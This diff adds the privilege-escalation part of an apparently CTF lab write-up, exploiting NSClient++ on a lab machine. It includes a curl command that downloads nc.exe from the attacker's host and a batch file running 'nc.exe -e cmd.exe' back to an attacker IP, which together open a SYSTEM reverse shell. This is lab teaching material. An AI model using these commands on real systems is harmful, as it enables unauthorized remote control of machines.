@@ -189,9 +189,71 @@ Login via ssh and get shell:
 Now if we go back to Program Files, we'll find the service referenced before: NSClient
 <img width="1083" height="568" alt="image" src="https://github.com/user-attachments/assets/b78761cb-d893-4d24-a2fd-cb1ae6f082dc" />
 
-Via some quick enumeration we can find the credentials for the software inside:
+Via some quick enumeration we can find the credentials for the software inside the .ini file:
 <img width="1080" height="766" alt="image" src="https://github.com/user-attachments/assets/e271c2af-10c1-45cc-83e7-0d3c4d061925" />
 <img width="1431" height="231" alt="image" src="https://github.com/user-attachments/assets/ddd319e4-f007-40ad-9331-0ca7720737ea" />
+
+Now port foward 8443 to yourself via ssh, so you can access the NSClient from your own local host:
+```bash
+ssh nadine@10.129.227.77 -L 8443:127.0.0.1:8443
+```
+Based on research from Exploit-DB (46802), NSClient++ allows execution of external scripts with SYSTEM privileges.
+
+Get nc.exe from nc github https://github.com/int0x33/nc.exe/ set up a python server:
+```bash
+python -m http.server
+```
+<img width="638" height="167" alt="image" src="https://github.com/user-attachments/assets/606e5159-6014-42bf-b728-b14dcd2f7320" />
+
+Then download the nc.exe to the machine:
+```bash
+curl 10.10.16.69/nc.exe -o C:\programdata\nc.exe
+```
+<img width="1025" height="117" alt="image" src="https://github.com/user-attachments/assets/71a3a9c4-76e2-4d1a-a589-a90e1cbcbd76" />
+
+And mount the malicious image:
+```bash
+echo C:\programdata\nc.exe -e cmd.exe 10.10.14.106 4444 > C:\programdata\exploit.bat
+```
+<img width="1098" height="40" alt="image" src="https://github.com/user-attachments/assets/56ff75a9-ab5d-4bdf-b612-d86d65a0e28a" />
+
+The resulting Program Data directory should be:
+<img width="1005" height="265" alt="image" src="https://github.com/user-attachments/assets/3338b53d-1386-4f1d-b991-bef78dfad31b" />
+
+Set up listener:
+<img width="617" height="131" alt="image" src="https://github.com/user-attachments/assets/1aa1a218-adc4-44cb-a2ba-9e6aa6e857fc" />
+
+Now login to the service running at port 8443 of your localhost, but beware, the service is feves, very slow and buggy:
+<img width="1286" height="542" alt="image" src="https://github.com/user-attachments/assets/5603b625-4248-4ce1-9978-5fa13c7e3ea4" />
+
+make sure these are enabled:
+<img width="1423" height="615" alt="image" src="https://github.com/user-attachments/assets/dc1440fe-893c-4e4e-8979-e447a77494ae" />
+
+Go to settings, scrips, external scripts:
+<img width="1470" height="746" alt="image" src="https://github.com/user-attachments/assets/67cbfa8e-1d44-4ba7-a4d2-b5fd1ae50dae" />
+
+Add, a new script, follows the imagem below:
+<img width="916" height="503" alt="image" src="https://github.com/user-attachments/assets/8d253eee-9972-45db-bd5d-a6177bc74dd8" />
+
+Save configuration and reload the service after:
+<img width="700" height="186" alt="image" src="https://github.com/user-attachments/assets/78cfba34-58d2-4d7d-8e61-be1df9a7ef63" />
+
+Execute the foobar script
+<img width="1222" height="402" alt="image" src="https://github.com/user-attachments/assets/879ee58c-6cb7-468d-b30d-d53a7194984c" />
+
+Get the root.txt
+<img width="728" height="816" alt="image" src="https://github.com/user-attachments/assets/eeb402ae-7011-4851-8561-d2f214a74c0f" />
+
+
+
+
+
+
+
+
+
+
+
 
 
 
